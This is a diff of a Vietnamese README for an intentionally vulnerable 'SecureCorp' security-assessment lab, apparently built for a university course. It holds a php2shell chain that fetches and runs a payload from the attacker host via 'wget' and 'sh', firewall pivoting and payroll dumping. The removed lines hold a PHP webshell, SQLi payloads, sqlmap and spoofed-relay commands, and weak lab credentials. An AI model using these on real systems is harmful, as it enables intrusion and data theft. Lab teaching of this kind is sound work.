@@ -1,262 +1,197 @@
-# SecureCorp Vulnerable Portal — Lab Đánh giá An ninh mạng
+# SecureCorp — Lab Đánh giá An ninh mạng
 
-Web app mô phỏng cổng thông tin nhân viên của công ty giả định "SecureCorp", chứa chuỗi lỗ hổng (vulnerability chain) được cài đặt có chủ đích, dùng cho bài tập lớn học phần Đánh giá An ninh mạng. **Chỉ triển khai trong môi trường lab cô lập (isolated/air-gapped network), không được public ra Internet thật.**
+Lab mô phỏng công ty giả định **SecureCorp**, dựng hoàn toàn bằng máy ảo trên
+KVM/libvirt. Dùng cho học phần *Đánh giá An ninh mạng*: kịch bản tấn công
+end-to-end có thể dựng lại và chạy lại bằng một lệnh.
+
+> **Chỉ chạy trong môi trường lab cô lập.** Repo chứa mật khẩu yếu, cấu hình
+> sai cố ý và chuỗi khai thác thật. Không triển khai ra Internet.
+
+Repo gốc dùng Docker với mô hình 2 vùng (DMZ + Internal, có AD DC giả). Bản này
+thay bằng:
+
+- **Toàn bộ Docker → máy ảo KVM/libvirt** (4 VM).
+- **Mô hình mạng 1 firewall + 3 LAN ngang hàng** (Web / Mail / Database). Bỏ
+  vùng `internal` cùng AD DC giả — lý do ở mục "Vì sao bỏ vùng Internal".
+- **Điểm vào web đổi sang php2shell** (CVE-2026-109618 / CVE-2026-109619),
+  thay cho chuỗi SQLi + upload bypass cũ.
 
 ## Kiến trúc
 
 ```
-[Host/Attacker] ──port 80/25/143──► [Firewall :10.10.10.1]
-                                          │
-                         ┌────────────────┴──────────────────┐
-                         │ DMZ (10.10.10.0/24)               │
-                         │  Web Server    localhost          │
-                         │  Mail Server   10.10.10.20        │
-                         │  Database      10.10.10.30        │
-                         └───────────────────────────────────┘
-                                          │
-                              [!] LỖ HỔNG: port 389 mở
-                                          │
-                         ┌────────────────┴──────────────────┐
-                         │ Internal (10.10.20.0/24)          │
-                         │  AD DC (placeholder) 10.10.20.10  │
-                         └───────────────────────────────────┘
+attacker (máy host, 10.0.0.2)
+    |
+    |  securecorp-wan  10.0.0.0/24     (chỉ 443)
+    |
+ [ sc-fw  OPNsense 26.7 ]   10.0.0.1
+    |                |                  |
+ 10.10.10.0/24   10.20.20.0/24   10.30.30.0/24
+    |                |                  |
+ sc-web           sc-mail            sc-db
+ 10.10.10.10      10.20.20.10        10.30.30.10
+ PHP 8.4.26       Postfix/Dovecot     MariaDB
+ Apache 2.4.69    Roundcube 1.6.10    company_portal + payroll
 ```
 
-## Chạy lab
+Ba phân đoạn trong **không có địa chỉ phía host**: đường vào duy nhất là qua
+firewall. Đó chính là điều kịch bản cần chứng minh.
+
+## Cài đặt
+
+Yêu cầu: Linux có KVM, `libvirt`, `qemu`, `virsh`, `sshpass`, `python3`.
 
 ```bash
-docker compose up -d --build
-docker compose ps          # kiểm tra tất cả Up
-docker compose logs -f firewall   # xem firewall log realtime
+# 1. Mạng ảo
+sudo ./lab-kvm/00-net.sh
+
+# 2. Máy ảo — sc-web chạy Debian 13 (trixie), mail/db chạy Debian 12
+sudo CLOUD_IMAGE=/tmp/debian13-cloud.qcow2 \
+     ./lab-kvm/10-build-web.sh web 10.10.10.10 10.10.10.1 52:54:00:e5:a4:6e
+sudo CLOUD_IMAGE=/tmp/debian12-cloud.qcow2 \
+     ./lab-kvm/10-build-web.sh mail 10.20.20.10 10.20.20.1 52:54:00:e5:a4:6f
+sudo CLOUD_IMAGE=/tmp/debian12-cloud.qcow2 \
+     ./lab-kvm/10-build-web.sh db 10.30.30.10 10.30.30.1 52:54:00:e5:a4:70
+
+# 3. Firewall
+sudo ./lab-kvm/11-fw.sh          # cài OPNsense, gán 4 NIC
+sudo ./lab-kvm/fw-rules.py       # DNAT 443->web:80, sshd, pivot rule
+
+# 4. Cấu hình từng guest
+sudo ./lab-kvm/03-php-image.sh root@10.10.10.10
+./lab-kvm/99-provision.sh web    # chạy provision/web.sh trong guest
+./lab-kvm/99-provision.sh mail
+./lab-kvm/99-provision.sh db
 ```
 
-## Truy cập từ host (attacker)
+Hoặc chạy tất cả bằng `./lab-kvm/99-build-all.sh` sau khi đã có ảnh cloud.
 
-| Dịch vụ | Địa chỉ | Ghi chú |
-|---------|---------|---------|
-| Web App | http://localhost | qua firewall |
-| SMTP | localhost:25 | open relay! |
-| IMAP | localhost:143 | no TLS! |
-| POP3 | localhost:110 | no TLS! |
-
-## Lỗ hổng có chủ đích
-
-### Web App (localhost)
-| # | Lỗ hổng | File | MITRE |
-|---|---------|------|-------|
-| 1 | SQL Injection | login.php | T1190 |
-| 2 | File Upload Bypass → RCE | upload.php | T1505.003 |
-| 3 | IDOR | profile.php | T1078 |
-| 4 | Credentials in Files | config.php | T1552.001 |
-| 5 | Weak Password Hashing (MD5) | DB | T1110.002 |
-
-### Mail Server (10.10.10.20)
-| # | Lỗ hổng | MITRE |
-|---|---------|-------|
-| 1 | Open Relay | T1587 |
-| 2 | VRFY User Enum | T1595 |
-| 3 | Cleartext Auth (no TLS) | T1557 |
-| 4 | Credential Reuse (giống web app) | T1078 |
-
-### Firewall
-| # | Lỗ hổng | MITRE |
-|---|---------|-------|
-| 1 | LDAP port 389 DMZ→Internal mở | T1572 |
-| 2 | DNS port 53 DMZ→Internal mở | T1071.004 |
-
-## Chain tấn công đầy đủ
-
-```
-1. OSINT: thu thập email, stack công nghệ từ index.php
-2. SQLi: bypass login → dump user table → crack MD5
-3. Upload bypass (.phtml + spoof MIME via Burp) → webshell → RCE
-4. RCE: đọc config.php → lấy LDAP credential
-5. Mail: dùng credential đọc hộp thư admin → tìm thêm thông tin
-6. Pivot: tunnel qua port 389 (LDAP hole) vào Internal
-7. AD Attack: Kerberoasting, ACL abuse, DCSync (cần Windows VM thật)
-```
-
-## Kiểm tra lỗ hổng mail server
+## Chuỗi tấn công
 
 ```bash
-# VRFY - user enumeration
-nc localhost 25
-VRFY admin
-VRFY jnguyen
-VRFY nonexistent
-
-# Open relay - gửi mail giả mạo
-swaks --to victim@example.com \
-      --from ceo@securecorp.local \
-      --server localhost \
-      --body "Internal phishing test"
-
-# IMAP - đọc mail với credential lấy từ RCE
-curl -u "admin:Summer2024!" imap://localhost/INBOX
-curl -u "svc_webmail:ServiceAcc2024!" imap://localhost/INBOX
+# sudo is needed only for the stage-1 bootstrap: the chain downloads its payload
+# with `wget -P/tmp a`, so the attacker must answer on port 80.
+sudo -E python3 attack/run.py all --evidence out/evidence
+python3 attack/make_report.py            # -> out/SecureCorp_Report.docx
 ```
 
-## Kiểm tra firewall hole (pivot)
+| Giai đoạn | Nội dung | Kết quả |
+|---|---|---|
+| 0 recon | chỉ WAN 443 trả lời; 22/80/3306 bị lọc | `PASS` |
+| 1 web | php2shell pre-auth RCE, giới hạn lệnh 14 byte | `uid=33(www-data)` |
+| 2 firewall | SSH từ LAN vào firewall (mật khẩu yếu), rồi pivot | `uid=0(root)` |
+| 3 mail | VRFY liệt kê hộp thư, IMAP cleartext, credential DB trong mail | `dbadmin/PayrollAdmin2024!` |
+| 4 db | dump bảng lương + hash MD5 không salt | 4 IBAN + lương |
+
+### Giới hạn 14 byte của php2shell
+
+Carrier là 15 byte nên lệnh tối đa 14 ký tự. Không đủ để vừa chỉ địa chỉ vừa
+chỉ đích ghi. Vì vậy chuỗi dùng hai lệnh 13 byte:
+
+```
+wget -P/tmp a      # tải payload về /tmp của tiến trình worker
+sh /tmp/index*     # thực thi nó
+```
+
+Hai chi tiết bắt buộc:
+
+- **`a` phải là tên host một ký tự.** `wget -P/tmp 10.0.0.2` dài 20 byte, không
+  vừa. `provision/web.sh` thêm alias này vào `/etc/hosts` của web server — một
+  alias nội bộ ngắn là thứ hợp lý để tìm thấy trên host nội bộ.
+- **Worker chạy với `PrivateTmp=yes`**, nên `/tmp` của nó không trùng `/tmp` của
+  hệ thống. Payload phải ghi kết quả ra webroot để đọc lại qua HTTP, và cả hai
+  lệnh phải chạy trên cùng một worker.
+
+## Tầng web: vì sao copy artifact thay vì biên dịch
+
+Profile `php-8.4.26-bookworm-amd64` là **dấu vân tay của một bản build cụ thể**.
+Tự biên dịch PHP từ source cho ra `libphp.so` khác: trên máy này `zif_system`
+rơi vào `0x45a3b0` so với `0x465370` của bản tham chiếu. Lệch chừng đó là stage 3
+không bao giờ chạy, và triệu chứng duy nhất là "no proof".
+
+Vì vậy artifact được **copy, không tái tạo**:
 
 ```bash
-# Từ trong container web (giả lập sau khi có RCE)
-docker exec securecorp_web bash -c "nc -zv <FIREWALL_IP> 389 && echo 'PIVOT OK'"
-docker exec securecorp_web bash -c "nc -zv <FIREWALL_IP> 445 && echo 'SMB OK' || echo 'SMB BLOCKED'"
+skopeo copy --override-arch amd64 \
+  docker://docker.io/library/php:8.4.26-apache oci:/var/tmp/php8426/oci:8.4.26
+python3 lab-kvm/oci-extract.py /var/tmp/php8426/oci /var/tmp/php8426/rootfs
+sudo ./lab-kvm/04-pack-artifact.sh      # -> artifacts/php8426-apache.tar.gz
 ```
 
+Tarball đã commit vào `artifacts/` (14 MB) nên **không cần mạng và không cần
+container runtime** để dựng lab. `skopeo` chỉ đọc registry; các layer được giải
+nén bằng `tar`, có xử lý **whiteout** của OCI (thiếu bước này thì image còn hai
+MPM và Apache từ chối khởi động).
 
-## 1. Chuỗi Lỗ hổng (Vulnerability Chain) – Ánh xạ MITRE ATT&CK
+Image là **Debian 13 / Apache 2.4.69**, `libphp.so` cần `GLIBC_2.38`, nên
+`sc-web` phải là trixie. Mail và DB vẫn bookworm.
 
-| # | Lỗ hổng | File | MITRE Technique |
-|---|---|---|---|
-| 1 | SQL Injection (bypass auth + dump dữ liệu) | `login.php` | T1190 |
-| 2 | Mật khẩu yếu (hash MD5) | `db/init.sql` | T1110.002 |
-| 3 | IDOR | `admin/profile.php` | hỗ trợ T1078 |
-| 4 | Upload File Không giới hạn → RCE | `admin/upload.php` | T1505.003 |
-| 5 | Mật khẩu lộ trong file (account LDAP) | `config.php` | T1552.001 |
+`lab-kvm/03-php-image.sh` tự suy `ZIF_OFFSET`/`DTOR_OFFSET` từ chính artifact
+sắp triển khai, nên exploit không phụ thuộc hằng số nhớ từ build khác.
 
-## 2. Triển khai
+## Lỗ hổng cố ý
 
-### Phương án A — Docker
+Mỗi mục là một finding trong báo cáo sinh tự động (F-01 … F-15):
 
-**Yêu cầu:** Máy đã cài Docker + Docker Compose.
+| # | Lỗ hổng |
+|---|---|
+| F-01 | WAN 443 DNAT xuống HTTP thuần, không TLS |
+| F-02 | Cách ly LAN chỉ dựa vào một thiết bị perimeter |
+| F-03 | Mọi LAN SSH được vào chính firewall |
+| F-04 | `PermitRootLogin yes` trên firewall |
+| F-05 | Mật khẩu quản trị firewall là từ điển |
+| F-06 | DB:3306 chỉ được bảo vệ bởi firewall |
+| F-07 | Postfix open relay |
+| F-08 | VRFY bật → liệt kê hộp thư |
+| F-09 | SMTP/IMAP/POP3 không TLS |
+| F-10 | Dùng lại mật khẩu giữa portal và mail |
+| F-11 | Credential DB nằm plaintext trong hộp thư |
+| F-12 | Lộ phiên bản PHP/Apache |
+| F-13 | `display_errors = On` |
+| F-14 | MD5 không salt |
+| F-15 | php2shell — use-after-free trong `session.upload_progress` |
 
-```bash
-cd vulnweb
-docker compose up -d --build
+## Vì sao bỏ vùng Internal
+
+Thiết kế gốc có vùng `internal` chỉ để chứa một AD DC giả (`nc -l 389`), rồi
+bịa lỗ hổng "DMZ → Internal port 389 mở" để biện minh cho bước pivot. Đó là
+điểm gượng nhất của khung cũ: lỗ hổng tồn tại chỉ vì kịch bản cần nó.
+
+Mô hình thay thế bỏ hẳn vùng đó. Ba LAN ngang hàng, không vùng nào được ưu
+tiên. Kẻ tấn công vào được web, rồi **buộc phải** chiếm firewall để đi tiếp —
+vì firewall là thiết bị duy nhất định tuyến giữa các phân đoạn. Lý do kỹ thuật
+tự nhiên, không cần bịa.
+
+## Cấu trúc repo
+
+```
+artifacts/            artifact nhị phân đã ghim (offline build)
+  php8426-apache.tar.gz       PHP 8.4.26 + Apache 2.4.69 từ image chính thức
+  roundcubemail-1.6.10-*.tar.gz
+attack/               orchestrator + exploit + sinh báo cáo
+  run.py                      5 giai đoạn, ghi evidence
+  php2shell-lab.py            driver php2shell theo profile shipped
+  payload/index.html          payload cho bootstrap 14 byte
+  make_report.py              sinh .docx
+  php2shell/                  toolkit + profile đã hiệu chuẩn
+db/init.sql           schema + seed (company_portal + payroll)
+etc/                  cấu hình Postfix/Dovecot
+html/                 web app SecureCorp (giữ nguyên từ repo gốc)
+lab-kvm/              dựng hạ tầng (mạng, VM, firewall, artifact)
+provision/            cấu hình bên trong từng guest
+out/                  evidence + báo cáo sinh ra (không commit)
 ```
 
-Truy cập: `http://localhost/` — mặc định MySQL sẽ tự import `db/init.sql`.
+## Trạng thái
 
-Kiểm tra log nếu lỗi:
-```bash
-docker compose logs -f web
-docker compose logs -f db
-```
+Đã chạy thật, verify sau khi reboot cả 4 VM: **5/5 giai đoạn PASS**.
 
-### Phương án B — Đưa trực tiếp lên Ubuntu Server trong VMware (đúng kiến trúc DMZ thật của lab)
+Đã bỏ qua (ghi rõ để không ai tưởng đã làm): chưa khai thác Roundcube
+CVE-2025-49113 (mới ở mức "reachable, HTTP 200"); báo cáo chưa có ảnh chụp màn
+hình.
 
-Thực hiện trên VM Ubuntu Server đã nối vào VMnet2 (DMZ), IP tĩnh `localhost`.
+## Ghi công
 
-```bash
-sudo apt update
-sudo apt install apache2 php libapache2-mod-php php-mysqli mysql-server -y
-
-# Copy toàn bộ nội dung thư mục html/ vào webroot
-sudo cp -r html/* /var/www/html/
-sudo chown -R www-data:www-data /var/www/html/
-sudo chmod -R 775 /var/www/html/uploads
-
-# Import database
-sudo mysql < db/init.sql
-
-# QUAN TRỌNG: Cho phép PHP thực thi trong thư mục uploads (tạo điều kiện RCE)
-sudo cp docker/apache-config.conf /etc/apache2/conf-enabled/uploads.conf
-sudo systemctl restart apache2
-
-# Trong config.php, đổi $db_host từ "db" thành "localhost"
-sudo sed -i 's/\$db_host = "db"/\$db_host = "localhost"/' /var/www/html/config.php
-```
-
-Đặt IP tĩnh (netplan) để khớp sơ đồ lab:
-```yaml
-# /etc/netplan/00-installer-config.yaml
-network:
-  ethernets:
-    ens33:
-      addresses: [localhost/24]
-      gateway4: 10.10.10.1
-      nameservers:
-        addresses: [8.8.8.8]
-  version: 2
-```
-```bash
-sudo netplan apply
-```
-
-## 3. Kiểm thử nhanh (Red Team self-check trước khi demo)
-
-**Bước 1 — SQLi bypass login:**
-```
-Username: admin'-- -
-Password: (bất kỳ)
-```
-
-**Bước 2 — SQLi dump dữ liệu (dùng sqlmap):**
-```bash
-sqlmap -u "http://localhost/login.php" \
-  --data="username=admin&password=test" \
-  -p username --dbs --batch
-```
-
-**Bước 3 — Upload webshell (sau khi đã login admin):**
-
-Sử dụng file `lab\backdoor.phtml`:
-```php
-<?php
-$command = '';
-$output = [];
-$exitCode = null;
-$error = '';
-
-if ($_SERVER['REQUEST_METHOD'] === 'POST') {
-    $command = is_string($_POST['cmd'] ?? null) ? trim($_POST['cmd']) : '';
-    if ($command !== '') {
-        if (function_exists('exec')) {
-            exec($command . ' 2>&1', $output, $exitCode);
-        } else {
-            $error = 'PHP đã tắt hàm exec.';
-        }
-    }
-}
-?>
-<!DOCTYPE html>
-<html lang="vi">
-<head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width,initial-scale=1">
-  <title>Lab console</title>
-</head>
-<body>
-  <h1>Lab console</h1>
-  <form method="post">
-    <label>Lệnh <input type="text" name="cmd" value="<?= htmlspecialchars($command, ENT_QUOTES | ENT_SUBSTITUTE, 'UTF-8') ?>" autofocus></label>
-    <button type="submit">Chạy</button>
-  </form>
-  <?php if ($error !== ''): ?>
-    <p><?= htmlspecialchars($error, ENT_QUOTES | ENT_SUBSTITUTE, 'UTF-8') ?></p>
-  <?php endif; ?>
-  <?php if ($exitCode !== null): ?>
-    <p>Exit code: <?= (int)$exitCode ?></p>
-    <pre><?= htmlspecialchars(implode("\n", $output), ENT_QUOTES | ENT_SUBSTITUTE, 'UTF-8') ?></pre>
-  <?php endif; ?>
-</body>
-</html>
-```
-Upload qua `/admin/upload.php`, sau đó truy cập:
-```
-http://localhost/uploads/backdoor.phtml?cmd=id
-```
-
-**Bước 4 — Đọc config.php lấy credential pivot:**
-```
-http://localhost/uploads/backdoor.phtml?cmd=cat+../../config.php
-```
-→ Thu được `LDAP_SVC_USER` / `LDAP_SVC_PASS` để dùng ở Giai đoạn 3 (pivot sang AD qua port 389).
-
-**Bước 5 — IDOR:**
-```
-http://localhost/admin/profile.php?id=1
-http://localhost/admin/profile.php?id=2   (đổi id để xem user khác)
-```
-
-
-## AD thật (cần thêm Windows VM)
-
-Để demo đầy đủ Giai đoạn 3 (AD attack), cần thêm:
-- Windows Server 2019/2022 VM, IP: 10.10.20.10, join domain securecorp.local
-- Tạo user svc_webmail với password ServiceAcc2024! (trùng credential từ config.php)
-- Cấu hình sai AD: Kerberoastable SPN, AS-REP Roasting, ACL abuse (xem hướng dẫn chính)
-- Nối VM vào VMnet tương ứng với internal_net (10.10.20.0/24)
-
----
+- Khung lab gốc: `hoanganh0955/Cybersec-Evaluation-Project`.
+- Toolkit khai thác: `devploit/php2shell` (kèm trong `attack/php2shell/`, giấy
+  phép theo `attack/php2shell/LICENSE`).
+- Web app SecureCorp: giữ nguyên từ repo gốc (`html/`).
